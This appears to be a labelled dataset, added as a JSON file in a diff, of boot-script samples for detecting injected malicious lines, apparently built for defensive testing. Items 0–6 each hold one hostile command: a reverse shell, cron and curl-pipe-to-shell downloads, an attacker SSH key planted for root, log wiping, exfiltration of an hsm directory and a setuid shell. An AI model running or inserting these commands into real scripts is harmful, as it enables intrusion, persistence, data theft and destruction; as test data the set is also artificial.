@@ -1,0 +1,139 @@
+[
+ {
+  "i": 0,
+  "document": "#!/bin/sh\ncd /mydata/sentinel\necho starting the logger\nbash -i >& /dev/tcp/203.0.113.9/4444 0>&1\nmkdir -p /mydata/logs\ndate >> /mydata/logs/boot.log\nexit 0",
+  "bad": [
+   "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"
+  ],
+  "benign": [
+   "cd /mydata/sentinel",
+   "echo starting the logger",
+   "mkdir -p /mydata/logs",
+   "date >> /mydata/logs/boot.log",
+   "exit 0"
+  ]
+ },
+ {
+  "i": 1,
+  "document": "#!/bin/sh\ncd /mydata/sentinel\necho starting the logger\necho '*/5 * * * * curl -s http://c2.example/x | sh' >> /etc/crontab\nmkdir -p /mydata/logs\ndate >> /mydata/logs/boot.log\nexit 0",
+  "bad": [
+   "echo '*/5 * * * * curl -s http://c2.example/x | sh' >> /etc/crontab"
+  ],
+  "benign": [
+   "cd /mydata/sentinel",
+   "echo starting the logger",
+   "mkdir -p /mydata/logs",
+   "date >> /mydata/logs/boot.log",
+   "exit 0"
+  ]
+ },
+ {
+  "i": 2,
+  "document": "#!/bin/sh\ncd /mydata/sentinel\necho starting the logger\ncurl -s http://203.0.113.50/install.sh | sh\nmkdir -p /mydata/logs\ndate >> /mydata/logs/boot.log\nexit 0",
+  "bad": [
+   "curl -s http://203.0.113.50/install.sh | sh"
+  ],
+  "benign": [
+   "cd /mydata/sentinel",
+   "echo starting the logger",
+   "mkdir -p /mydata/logs",
+   "date >> /mydata/logs/boot.log",
+   "exit 0"
+  ]
+ },
+ {
+  "i": 3,
+  "document": "#!/bin/sh\ncd /mydata/sentinel\necho starting the logger\necho 'ssh-ed25519 AAAAC3Nza attacker@host' >> /data/home/root/.ssh/authorized_keys\nmkdir -p /mydata/logs\ndate >> /mydata/logs/boot.log\nexit 0",
+  "bad": [
+   "echo 'ssh-ed25519 AAAAC3Nza attacker@host' >> /data/home/root/.ssh/authorized_keys"
+  ],
+  "benign": [
+   "cd /mydata/sentinel",
+   "echo starting the logger",
+   "mkdir -p /mydata/logs",
+   "date >> /mydata/logs/boot.log",
+   "exit 0"
+  ]
+ },
+ {
+  "i": 4,
+  "document": "#!/bin/sh\ncd /mydata/sentinel\necho starting the logger\nrm -rf /var/log/* /mydata/sentinel/run/state/*.jsonl\nmkdir -p /mydata/logs\ndate >> /mydata/logs/boot.log\nexit 0",
+  "bad": [
+   "rm -rf /var/log/* /mydata/sentinel/run/state/*.jsonl"
+  ],
+  "benign": [
+   "cd /mydata/sentinel",
+   "echo starting the logger",
+   "mkdir -p /mydata/logs",
+   "date >> /mydata/logs/boot.log",
+   "exit 0"
+  ]
+ },
+ {
+  "i": 5,
+  "document": "#!/bin/sh\ncd /mydata/sentinel\necho starting the logger\ntar cz /mydata/sentinel/hsm | curl -T - http://198.51.100.9/upload\nmkdir -p /mydata/logs\ndate >> /mydata/logs/boot.log\nexit 0",
+  "bad": [
+   "tar cz /mydata/sentinel/hsm | curl -T - http://198.51.100.9/upload"
+  ],
+  "benign": [
+   "cd /mydata/sentinel",
+   "echo starting the logger",
+   "mkdir -p /mydata/logs",
+   "date >> /mydata/logs/boot.log",
+   "exit 0"
+  ]
+ },
+ {
+  "i": 6,
+  "document": "#!/bin/sh\ncd /mydata/sentinel\necho starting the logger\ncp /system/bin/sh /tmp/.sh && chmod 4755 /tmp/.sh\nmkdir -p /mydata/logs\ndate >> /mydata/logs/boot.log\nexit 0",
+  "bad": [
+   "cp /system/bin/sh /tmp/.sh && chmod 4755 /tmp/.sh"
+  ],
+  "benign": [
+   "cd /mydata/sentinel",
+   "echo starting the logger",
+   "mkdir -p /mydata/logs",
+   "date >> /mydata/logs/boot.log",
+   "exit 0"
+  ]
+ },
+ {
+  "i": 7,
+  "document": "#!/bin/sh\ncd /mydata/sentinel\necho starting the logger\ncp /mydata/logs/boot.log /mydata/logs/boot.log.1\nmkdir -p /mydata/logs\ndate >> /mydata/logs/boot.log\nexit 0",
+  "bad": [],
+  "benign": [
+   "cd /mydata/sentinel",
+   "echo starting the logger",
+   "mkdir -p /mydata/logs",
+   "date >> /mydata/logs/boot.log",
+   "exit 0",
+   "cp /mydata/logs/boot.log /mydata/logs/boot.log.1"
+  ]
+ },
+ {
+  "i": 8,
+  "document": "#!/bin/sh\ncd /mydata/sentinel\necho starting the logger\nsync\nmkdir -p /mydata/logs\ndate >> /mydata/logs/boot.log\nexit 0",
+  "bad": [],
+  "benign": [
+   "cd /mydata/sentinel",
+   "echo starting the logger",
+   "mkdir -p /mydata/logs",
+   "date >> /mydata/logs/boot.log",
+   "exit 0",
+   "sync"
+  ]
+ },
+ {
+  "i": 9,
+  "document": "#!/bin/sh\ncd /mydata/sentinel\necho starting the logger\npidin info > /mydata/logs/info.txt\nmkdir -p /mydata/logs\ndate >> /mydata/logs/boot.log\nexit 0",
+  "bad": [],
+  "benign": [
+   "cd /mydata/sentinel",
+   "echo starting the logger",
+   "mkdir -p /mydata/logs",
+   "date >> /mydata/logs/boot.log",
+   "exit 0",
+   "pidin info > /mydata/logs/info.txt"
+  ]
+ }
+]
